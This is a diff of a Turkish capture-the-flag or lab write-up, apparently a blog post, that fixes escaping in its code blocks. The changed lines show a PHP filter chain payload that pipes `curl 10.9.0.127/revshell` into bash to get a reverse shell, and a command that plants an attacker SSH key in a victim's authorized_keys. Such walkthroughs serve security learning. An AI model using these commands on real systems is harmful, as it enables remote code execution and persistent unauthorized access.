@@ -76,7 +76,7 @@ Bizim makinemizde de filter chain dediğimiz yöntemi kullanarak uzaktan kod ça
 Kali makineme  [https://github.com/synacktiv/php\_filter\_chain\_generator.git](https://github.com/synacktiv/php_filter_chain_generator.git) reposunu kurdum.
 <div class="code-window">
 <br>
-<span class="highlight">nzy@kali$</span> git clone [https://github.com/synacktiv/php\_filter\_chain\_generator.git](https://github.com/synacktiv/php_filter_chain_generator.git)
+<span class="highlight">nzy@kali$</span> git clone https://github.com/synacktiv/php_filter_chain_generator.git
 </div>
 
 
@@ -99,7 +99,7 @@ Kurban sistem üzerinden bu oluşturduğumuz shelle bağlanarak uzaktan kod çal
 Shell’i oluşturup erişilebilir hale getirdikten sonra kurban sistem URL’sine, indirdiğimiz aracı kullanarak filter chain oluşturalım.
 <div class="code-window">
 <br>
-<span class="highlight">nzy@kali$</span> python3 php\_filter\_chain\_generator.py --chain '?= \`curl -s -L 10.9.0.127/revshell|bash\` ?'
+<span class="highlight">nzy@kali$</span> python3 php_filter_chain_generator.py --chain '&lt;?= `curl -s -L 10.9.0.127/revshell|bash` ?&gt;'
 </div>
 
 Bunun çıktısındaki uzun satırları kopyalayalım, 5. adımda bu çıktıları kopyalayacağız.
@@ -155,7 +155,7 @@ Shell terminale geri dönelim ve ssh anahtarını dosyaya ekleyelim.
 
 <div class="code-window">
 <br>
-<span class="highlight">nzy@kali$</span> echo "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAINoaiZgti9CA7VtKc8G6LUaUIP9QJL/mO4GT/KSWI1Sg root@kali" > /home/comte/.ssh/authorized\_keys
+<span class="highlight">nzy@kali$</span> echo "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAINoaiZgti9CA7VtKc8G6LUaUIP9QJL/mO4GT/KSWI1Sg root@kali" > /home/comte/.ssh/authorized_keys
 </div>
 
 Ekledikten sonra kendi Kali makinemiz üzerinde ssh comte@ip\_adress komutu ile giriş yapabiliriz.
